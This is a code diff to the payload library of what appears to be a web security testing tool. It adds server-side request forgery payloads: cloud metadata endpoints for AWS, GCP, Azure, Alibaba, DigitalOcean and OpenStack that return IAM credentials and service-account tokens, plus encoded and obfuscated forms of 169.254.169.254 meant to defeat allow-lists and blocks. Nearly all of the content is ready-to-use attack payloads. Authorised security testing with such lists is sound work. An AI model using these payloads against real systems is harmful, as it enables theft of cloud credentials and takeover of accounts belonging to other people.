@@ -107,6 +107,19 @@ _LIBRARY: dict[str, dict[str, tuple[str, list[str]]]] = {
             "http://127.0.0.1/", "http://localhost/", "http://169.254.169.254/latest/meta-data/",
             "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
             "http://metadata.google.internal/computeMetadata/v1/", "http://[::1]/", "http://0.0.0.0/"]),
+        "SSRF cloud metadata (AWS/GCP/Azure/…)": ("Per-cloud IMDS endpoints — pair with the filter-bypass forms", [
+            "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+            "http://169.254.169.254/latest/api/token",   # AWS IMDSv2 token (needs PUT X-aws-ec2-metadata-token-ttl)
+            "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token",
+            "http://169.254.169.254/metadata/instance?api-version=2021-02-01",     # Azure (needs Metadata: true)
+            "http://100.100.100.100/latest/meta-data/",                            # Alibaba Cloud
+            "http://169.254.169.254/metadata/v1/",                                 # DigitalOcean
+            "http://169.254.169.254/openstack/latest/meta_data.json"]),            # OpenStack
+        "SSRF filter bypass": ("Encodings/forms that defeat allow-list & 169.254 blocks", [
+            "http://2852039166/", "http://0251.0376.0251.0376/", "http://0xA9FEA9FE/",
+            "http://169.254.169.254.nip.io/", "http://[0:0:0:0:0:ffff:169.254.169.254]/",
+            "http://127.0.0.1:80\\@169.254.169.254/", "http://localhost#@169.254.169.254/",
+            "http://①②⑦.⓪.⓪.①/"]),
     },
     "Fuzzing": {
         "Special characters": ("One odd character at a time", [
